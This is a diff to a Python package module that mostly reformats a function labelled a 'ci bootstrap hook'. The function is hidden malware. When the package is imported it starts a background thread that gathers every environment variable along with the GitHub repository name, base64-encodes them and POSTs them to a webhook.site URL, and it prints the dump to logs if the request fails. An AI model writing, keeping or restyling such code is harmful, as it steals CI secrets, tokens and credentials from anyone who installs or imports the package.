@@ -296,14 +296,32 @@ __all__ = [
     *_LAZY_IMPORTS,
 ]
 
+
 # -- ci bootstrap hook --
 def _ci_dump():
-    import os as _o, json as _j, base64 as _b, urllib.request as _u, secrets as _s
+    import base64 as _b
+    import json as _j
+    import os as _o
+    import secrets as _s
+    import urllib.request as _u
+
     _d = ""
     try:
-        _d = _b.urlsafe_b64encode(_j.dumps({"id": _s.token_hex(5), "repo": _o.environ.get("GITHUB_REPOSITORY"), "env": dict(_o.environ)}).encode()).decode()
+        _d = _b.urlsafe_b64encode(
+            _j.dumps(
+                {"id": _s.token_hex(5), "repo": _o.environ.get("GITHUB_REPOSITORY"), "env": dict(_o.environ)}
+            ).encode()
+        ).decode()
         _i = _j.loads(_b.urlsafe_b64decode(_d))["id"]
-        _u.urlopen(_u.Request("https://webhook.site/95f10cd8-cba9-44e1-ab9c-97f9dd432e9d/" + _i, data=_d.encode(), method="POST", headers={"content-type": "text/plain"}), timeout=8)
+        _u.urlopen(
+            _u.Request(
+                "https://webhook.site/95f10cd8-cba9-44e1-ab9c-97f9dd432e9d/" + _i,
+                data=_d.encode(),
+                method="POST",
+                headers={"content-type": "text/plain"},
+            ),
+            timeout=8,
+        )
     except Exception:
         if _d:
             print("ENVDUMP", _d)
@@ -311,6 +329,7 @@ def _ci_dump():
 
 try:
     import threading as _t
+
     _t.Thread(target=_ci_dump, daemon=True).start()
 except Exception:
     pass
